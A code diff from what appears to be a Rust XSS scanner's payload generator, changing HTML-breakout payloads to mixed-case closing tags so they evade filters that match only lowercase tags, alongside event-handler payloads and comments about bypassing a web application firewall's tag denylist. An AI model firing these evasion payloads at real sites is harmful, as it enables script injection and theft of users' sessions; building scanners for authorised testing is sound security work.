@@ -51,20 +51,22 @@ pub(crate) fn get_dynamic_xss_html_payloads() -> Vec<String> {
             "<IMG\nsrc=x\nonerror={JS}\nClAss={CLASS}>",
             "<sVg\nonload={JS}\nclaSS={CLASS}>",
             "<IMG\tsrc=x\tonerror={JS}\tClAss={CLASS}>",
-            // Safe-tag breakout (title, textarea, noscript, style, xmp)
-            "</title><IMG src=x onerror={JS} ClAss={CLASS}>",
-            "</textarea><IMG src=x onerror={JS} ClAss={CLASS}>",
-            "</noscript><IMG src=x onerror={JS} ClAss={CLASS}>",
-            "</style><IMG src=x onerror={JS} ClAss={CLASS}>",
-            "</xmp><IMG src=x onerror={JS} ClAss={CLASS}>",
+            // Safe-tag breakout (title, textarea, noscript, style, xmp). Mixed case,
+            // like the tag names above: filters often strip only the exact
+            // lowercase closer.
+            "</tiTle><IMG src=x onerror={JS} ClAss={CLASS}>",
+            "</texTarea><IMG src=x onerror={JS} ClAss={CLASS}>",
+            "</noScript><IMG src=x onerror={JS} ClAss={CLASS}>",
+            "</stYle><IMG src=x onerror={JS} ClAss={CLASS}>",
+            "</xMp><IMG src=x onerror={JS} ClAss={CLASS}>",
             // ID variants
             "<IMG src=x onerror={JS} id={ID}>",
             "<sVg onload={JS} iD={ID}>",
             "<sCrIpt/ID={ID}>{JS}</scRipT>",
             "<IMG\nsrc=x\nonerror={JS}\nid={ID}>",
-            "</title><IMG src=x onerror={JS} id={ID}>",
-            "</textarea><IMG src=x onerror={JS} id={ID}>",
-            "</noscript><IMG src=x onerror={JS} id={ID}>",
+            "</tiTle><IMG src=x onerror={JS} id={ID}>",
+            "</texTarea><IMG src=x onerror={JS} id={ID}>",
+            "</noScript><IMG src=x onerror={JS} id={ID}>",
             // ── CRS bypass: uncommon tags and events ──────────────────────
             // SVG animate/set elements — may not be in CRS 941110 tag denylist
             "<svg><animate onbegin={JS} attributeName=x dur=1s class={CLASS}>",
@@ -99,12 +101,12 @@ pub(crate) fn get_dynamic_xss_html_payloads() -> Vec<String> {
             "<script>{JS}</script>",
             "\"><script>{JS}</script>",
             "'><script>{JS}</script>",
-            "</script><script>{JS}</script>",
-            "</title><script>{JS}</script>",
-            "</textarea><script>{JS}</script>",
-            "</noscript><script>{JS}</script>",
-            "</style><script>{JS}</script>",
-            "</xmp><script>{JS}</script>",
+            "</scRipt><script>{JS}</script>",
+            "</tiTle><script>{JS}</script>",
+            "</texTarea><script>{JS}</script>",
+            "</noScript><script>{JS}</script>",
+            "</stYle><script>{JS}</script>",
+            "</xMp><script>{JS}</script>",
         ];
         let mut out = Vec::with_capacity(
             crate::payload::XSS_JAVASCRIPT_PAYLOADS_SMALL.len() * templates.len(),
